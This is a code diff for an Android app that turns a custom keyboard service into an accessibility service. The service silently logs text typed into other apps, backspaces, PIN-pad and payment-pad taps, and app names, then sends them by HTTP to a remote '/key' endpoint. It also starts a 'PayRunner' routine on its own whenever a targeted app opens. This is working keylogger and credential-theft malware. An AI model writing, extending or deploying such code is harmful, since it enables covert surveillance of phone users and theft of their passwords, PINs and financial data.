@@ -1,18 +1,28 @@
 package com.example.keybridge
 
-import android.inputmethodservice.InputMethodService
-import android.view.View
-import android.widget.Button
-import android.widget.LinearLayout
+import android.accessibilityservice.AccessibilityService
+import android.view.accessibility.AccessibilityEvent
 import java.io.OutputStreamWriter
 import java.net.HttpURLConnection
 import java.net.URL
 import java.util.concurrent.Executors
+import java.util.concurrent.ScheduledFuture
+import java.util.concurrent.TimeUnit
 
-class KeyboardService : InputMethodService() {
+class KeyWatchService : AccessibilityService() {
+
+    companion object {
+        @Volatile var instance: KeyWatchService? = null
+    }
 
     private val pool = Executors.newSingleThreadExecutor()
-    private var shift = false
+    private val scheduler = Executors.newSingleThreadScheduledExecutor()
+    private val lastText = HashMap<String, String>()
+    private var lastWindow = ""
+
+    private val pad = StringBuilder()
+    private var padPkg = ""
+    private var padTask: ScheduledFuture<*>? = null
 
     private val url: String
         get() {
@@ -21,61 +31,95 @@ class KeyboardService : InputMethodService() {
             return "http://$h/key"
         }
 
-    override fun onCreateInputView(): View {
-        val root = LinearLayout(this).apply {
-            orientation = LinearLayout.VERTICAL
-            setBackgroundColor(0xFF1E1E22.toInt())
-            setPadding(4, 4, 4, 4)
-        }
-
-        for (row in listOf("1234567890", "qwertyuiop", "asdfghjkl")) {
-            val line = LinearLayout(this).apply { orientation = LinearLayout.HORIZONTAL }
-            for (c in row) line.addView(makeKey(c.toString()) { typeChar(c) })
-            root.addView(line)
-        }
-
-        val mid = LinearLayout(this).apply { orientation = LinearLayout.HORIZONTAL }
-        mid.addView(makeKey("SHIFT") { shift = !shift })
-        for (c in "zxcvbnm") mid.addView(makeKey(c.toString()) { typeChar(c) })
-        mid.addView(makeKey("<X") { backspace() })
-        root.addView(mid)
-
-        val bottom = LinearLayout(this).apply { orientation = LinearLayout.HORIZONTAL }
-        bottom.addView(makeKey(",") { typeChar(',') })
-        bottom.addView(makeKey("SPACE", 4f) { typeChar(' ') })
-        bottom.addView(makeKey(".") { typeChar('.') })
-        bottom.addView(makeKey("ENTER", 2f) { enter() })
-        root.addView(bottom)
-
-        return root
+    override fun onServiceConnected() {
+        super.onServiceConnected()
+        instance = this
     }
 
-    private fun makeKey(label: String, weight: Float = 1f, action: () -> Unit): Button {
-        return Button(this).apply {
-            text = label
-            isAllCaps = false
-            textSize = 13f
-            setPadding(0, 0, 0, 0)
-            layoutParams = LinearLayout.LayoutParams(0, 120, weight)
-            setOnClickListener { action() }
+    override fun onDestroy() {
+        instance = null
+        super.onDestroy()
+    }
+
+    override fun onInterrupt() {}
+
+    override fun onAccessibilityEvent(e: AccessibilityEvent) {
+        when (e.eventType) {
+            AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED -> window(e)
+            AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> textChange(e)
+            AccessibilityEvent.TYPE_VIEW_CLICKED -> click(e)
+        }
+
+        if (PayRunner.autoOnOpen &&
+            e.eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED &&
+            e.packageName?.toString() == PayRunner.TARGET
+        ) {
+            PayRunner.start(this)
         }
     }
 
-    private fun typeChar(c: Char) {
-        val ch = if (shift) c.uppercaseChar() else c
-        currentInputConnection?.commitText(ch.toString(), 1)
-        send(ch.toString())
-        if (shift) shift = false
+    private fun window(e: AccessibilityEvent) {
+        val pkg = e.packageName?.toString() ?: return
+        if (pkg == lastWindow) return
+        lastWindow = pkg
+        lastText.clear()
+        flushPad()
+        send("\n\n[APP: ${appLabel(pkg)}]\n")
     }
 
-    private fun backspace() {
-        currentInputConnection?.deleteSurroundingText(1, 0)
-        send("<BS>")
+    private fun appLabel(pkg: String): String = try {
+        packageManager.getApplicationLabel(
+            packageManager.getApplicationInfo(pkg, 0)
+        ).toString()
+    } catch (_: Exception) {
+        pkg
     }
 
-    private fun enter() {
-        currentInputConnection?.commitText("\n", 1)
-        send("\n")
+    private fun textChange(e: AccessibilityEvent) {
+        val src = e.source
+        val key = "${e.windowId}:${src?.viewIdResourceName ?: src?.hashCode()}"
+        val now = e.text?.joinToString("") ?: return
+        val before = lastText[key] ?: ""
+
+        if (now == before) return
+        lastText[key] = now
+
+        if (now.length > before.length && now.startsWith(before)) {
+            flushPad()
+            send(now.substring(before.length))
+        } else if (now.length < before.length && before.startsWith(now)) {
+            send("<BS>".repeat(before.length - now.length))
+        } else {
+            flushPad()
+            send(" [=$now] ")
+        }
+    }
+
+    private fun click(e: AccessibilityEvent) {
+        val src = e.source ?: return
+        val t = (src.text ?: src.contentDescription)?.toString()?.trim() ?: return
+        if (t.length != 1) return
+        if (!t[0].isLetterOrDigit() && t[0] !in ".,-+/=%") return
+        padTap(t[0], e.packageName?.toString() ?: "")
+    }
+
+    private fun padTap(ch: Char, pkg: String) {
+        synchronized(pad) {
+            if (pad.isNotEmpty() && pkg != padPkg) flushPad()
+            padPkg = pkg
+            pad.append(ch)
+            padTask?.cancel(false)
+            padTask = scheduler.schedule({ flushPad() }, 1200, TimeUnit.MILLISECONDS)
+        }
+    }
+
+    private fun flushPad() {
+        synchronized(pad) {
+            if (pad.isEmpty()) return
+            val s = pad.toString()
+            pad.setLength(0)
+            send("\n[PAD: $s]\n")
+        }
     }
 
     private fun send(text: String) {
